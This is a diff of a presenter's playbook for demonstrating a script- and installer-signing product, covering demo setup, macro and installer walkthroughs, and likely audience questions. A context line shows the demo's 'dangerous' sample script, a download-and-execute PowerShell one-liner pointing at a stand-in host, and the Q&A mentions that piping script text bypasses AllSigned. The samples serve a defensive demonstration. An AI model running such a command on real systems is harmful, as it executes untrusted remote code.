@@ -4,6 +4,8 @@
 
 In 15 minutes, you'll show a harmless script signed automatically, a dangerous one blocked, and a risky one approved by a second person. Then you'll show the signature breaking when the script changes, and the log of everything that happened.
 
+Two optional extras, for Office macros and for installers, take about three minutes each.
+
 ![A script's journey, and who does what](diagrams/journey.png)
 
 ## Set up, the day before
@@ -13,7 +15,7 @@ In 15 minutes, you'll show a harmless script signed automatically, a dangerous o
 | Two accounts | One with **Submitter**, one with **Approver** and **Administrator**. Nobody can approve their own script, so one isn't enough |
 | Two browser windows | One signed in as each person. Use separate profiles, so they don't sign each other out |
 | Three scripts | Save the ones below on your desktop |
-| A Windows computer | One that trusts the test certificate, with PowerShell open in your downloads folder. If you don't have one, use the backup plan |
+| A Windows computer | One that trusts the test certificate and runs only signed scripts (`AllSigned`, set by Group Policy), with PowerShell open in your downloads folder. If you don't have one, use the backup plan |
 | Network | Check that you can reach the site from the room you'll present in |
 
 **Harmless.** Save as `Get-LargeFiles.ps1`:
@@ -43,7 +45,7 @@ Invoke-Expression (Invoke-WebRequest "https://example.invalid/update.ps1").Conte
 
 ## On the day
 
-1. Upload the harmless script 10 minutes early, so you have a finished one ready.
+1. Upload the harmless script 10 minutes early, so you have a finished one ready. If you're showing an installer, upload that then too.
 2. Sign in to both windows again. Sessions last up to an hour.
 3. Close anything private. The audit log and **Users** page show real names.
 
@@ -133,7 +135,7 @@ Open **Audit log** as the administrator.
 
 ## Three more minutes: Office macros
 
-Add this if your audience uses macros and they're turned on at your site. The day before, make a workbook with a macro in it and save it as `.xlsm`. This one saves the sheet as a PDF:
+Add this if your audience uses macros and signing them is turned on at your site. The day before, make a workbook with a macro in it and save it as `.xlsm`. This one saves the sheet as a PDF:
 
 ```vb
 Sub SaveReport()
@@ -147,13 +149,35 @@ End Sub
    ![What the checks found, and the macros in the workbook](images/macro-findings.png){.part}
 
 3. Choose **Approve these macros**. Show that the signed file is ready.
-4. If you have a Windows computer set up with SOP 19, open your original, and the macro doesn't run. Then open the signed copy, and it does.
+4. If you have a Windows computer set up with SOP 19, open your original, and the macro doesn't run. Then open the signed copy, and it does. Clear the signed copy's download mark first: right-click it, choose **Properties**, tick **Unblock** and choose **OK**.
 
 ::: say
 "Macros are how a lot of attacks arrive, and most people can't see what's inside one. Brigalow opens the workbook up, points out the risky parts and shows a reviewer every line. Then it signs the macros and forms, not the rest of the workbook."
 :::
 
-Practise step 4 on the same computer first. We've tested it with Office 2024, but not with every version.
+Practise step 4 on the same computer first. We've tested it with Office 2024, but not with Microsoft 365 Apps or older versions.
+
+## Three more minutes: an installer
+
+Add this if your audience installs software from suppliers or builds its own, and signing programs is turned on at your site.
+
+The day before, find an unsigned `.msi`. One your own team built is best. Upload it before the demonstration starts, because Brigalow checks an installer by itself and your scripts would have to wait.
+
+1. As the author, open **Scripts** and point to **Where did it come from?** Brigalow won't accept a program or installer without an answer.
+2. As the reviewer, open the installer from **Approvals**. Show what the uploader said, then what the checks found and what the installer would do.
+
+   ![What the checks found, and what the installer would do](images/program-findings.png){.part}
+
+3. Choose **Reject this installer** and give a reason, or approve it if you've really checked it.
+4. Show this picture of one that was blocked.
+
+   ![An installer blocked for starting PowerShell with a hidden command](images/program-blocked.png){.part}
+
+::: say
+"Nobody can read a finished program, so a person decides on every one. Brigalow asks where it came from, and shows the reviewer every command the installer would run. This one hid a command, so it was blocked, and nobody can override that."
+:::
+
+If someone asks what happens on the computer, say that Windows runs unsigned programs until you turn on App Control. *How Script Signing Works*, part 4, has the pictures.
 
 # If something goes wrong
 
@@ -162,37 +186,42 @@ Practise step 4 on the same computer first. We've tested it with Office 2024, bu
 | The checks are slow | Keep talking about the sandbox, and use the script you uploaded earlier |
 | A script couldn't finish | Say so: "The checks didn't finish, so it wasn't signed. It never signs by default." Then use the earlier one |
 | Sign-in fails | Use the pictures in this document |
-| No Windows computer | Show the results table in *How Script Signing Works*, part 4. They're real results |
+| No Windows computer | Show the results in *How Script Signing Works*, part 4, or the pictures in *Test Evidence*. They're real |
 | You're asked something you don't know | Write it down and follow up. Don't guess about security |
 
 # Questions they'll ask
 
 **Has it been tested?**
-Yes, from start to finish on a real Azure site: uploading, checking, approving, signing, running on Windows, sending the log to Azure, and restoring the database. Nobody outside the project has tested its security yet, so arrange that before you rely on it.
+Yes, from start to finish on a real Azure site. Five people used it on five Windows Server 2025 computers to upload, review, sign, share and run scripts, a workbook, a program and an installer. All 431 log entries reached Microsoft Sentinel unchanged. We've also practised restoring the database. *Test Evidence* has the results.
+
+We haven't tested Windows 11, Microsoft 365 Apps or heavy use. Nobody outside the project has tested its security yet, so arrange that before you rely on it.
 
 **Is it certified?**
 No. Brigalow isn't certified under any scheme, and hasn't had an outside security test. Your assessor decides whether it suits you.
 
 **Where does our data go?**
-Everything runs in your own Azure subscription, in an Australian region. If you turn on timestamps, a fingerprint goes to an outside service. Scripts never do.
+Everything runs in your own Azure subscription, in an Australian region. If you turn on timestamps, a fingerprint goes to an outside service. Your files never do.
 
 **Does signed mean safe?**
-It means the script passed the checks or a named person accepted it, and nobody has changed it since. That's a lot better than today, but it isn't a guarantee.
+It means the file passed the checks or a named person accepted it, and nobody has changed it since. That's a lot better than today, but it isn't a guarantee.
 
 **Can someone get around it?**
-Signing doesn't stop unsigned scripts. Windows does, with `AllSigned` and App Control. We tested both, and we recommend using both.
+Signing doesn't stop unsigned files. Windows does, once you turn on two settings. `AllSigned` refuses unsigned scripts, but someone can still get past it on purpose by piping a script's text into PowerShell. App Control takes away most of what that script can do, and blocks unsigned programs. We tested both, and we recommend using both. Set `AllSigned` with Group Policy, because it's easier to get past when it's set on each computer.
 
 **What happens if it goes down?**
-Scripts that are already signed keep working, because computers check signatures by themselves. You can't sign new ones until it's back.
+Files that are already signed keep working, because computers check signatures by themselves. You can't sign new ones until it's back.
 
 **Can it sign Office macros?**
-Yes, if you turn it on. It takes current Word, Excel and PowerPoint files, and a person reads every macro before it's signed. We've tested the signed files in Excel, Word and PowerPoint 2024. If you use another version, test it first.
+Yes, if you turn it on. It takes current Word, Excel and PowerPoint files, and a person reads every macro before it's signed. Signed macros ran in Excel, Word and PowerPoint 2024 with the strictest settings, and unsigned ones didn't. If you use another version, test it first.
 
-**Does it run macros to see what they do?**
-No. That needs Windows and Office. It scans the file, points out risks in the code and shows a reviewer every line.
+**Can it sign programs and installers?**
+Yes, if you turn it on. It takes `.exe`, `.dll` and `.msi` files up to 50 MB, and a person decides on every one. It won't sign drivers, or files someone else has already signed.
+
+**Does it run macros and programs to see what they do?**
+No. It runs only scripts. It scans the others for malware and points out risks. A reviewer can read every line of a macro, and every command an installer runs. For a program, they check where it came from and try it on a spare computer.
 
 **Does it help with ASD Essentials or the Essential Eight?**
-Yes, with parts of both, mainly making sure only checked and authorised scripts run. It can help with macros too, once you've tested that. It doesn't make you compliant by itself. Section 10 of the *Security* document says what it covers and what you still have to do.
+Yes, with parts of both, mainly making sure only checked and authorised scripts run. It can help with macros, programs and installers too. It doesn't make you compliant by itself. Section 10 of the *Security* document says what it covers and what you still have to do.
 
 **How does it compare with other products?**
 Ask any product the same questions. Where are the keys? Can an administrator override a block? Can I check the audit log without trusting the vendor? Can I read the source code? For Brigalow, the answers are: in an HSM in Australia, no, yes, and yes.
@@ -200,11 +229,11 @@ Ask any product the same questions. Where are the keys? Can an administrator ove
 **Can we run it ourselves, without Azure?**
 Yes, with your own server, PostgreSQL and an HSM. That takes more setting up, and needs testing with your HSM.
 
-**Does it check scripts against threat intelligence?**
-Yes. It works with any TAXII 2.1 feed, for files, domains, addresses and links. It keeps checking after a script is signed, and stops downloads if something in it is listed later.
+**Does it check files against threat intelligence?**
+Yes. It works with any TAXII 2.1 feed, for files, domains, addresses and links. It keeps checking after a file is signed, and stops downloads if something in it is listed later.
 
 **Will it email our approvers?**
-Yes, from your own Microsoft 365 mailbox, with reminders. They still have to sign in and read the script before they can approve it.
+Yes, from your own Microsoft 365 mailbox, with reminders. They still have to sign in to approve anything.
 
 **What does it cost to run?**
 It uses eight Azure services. The *Azure Deployment Guide*, section 2, lists what each one charges for.
@@ -212,7 +241,7 @@ It uses eight Azure services. The *Azure Deployment Guide*, section 2, lists wha
 # After the demonstration
 
 1. Send *How Script Signing Works* to everyone who came.
-2. Send *Solution Design* and *Security* to anyone who'll assess it. Keep this playbook for yourself.
+2. Send *Solution Design*, *Security* and *Test Evidence* to anyone who'll assess it. Keep this playbook for yourself.
 3. Write down every question you couldn't answer, with a name and a date.
 4. Reject or finish anything you left waiting in **Approvals**.
-5. If they want to go further, suggest a trial on a test subscription with a handful of their real scripts.
+5. If they want to go further, suggest a trial on a test subscription with a handful of their real files.
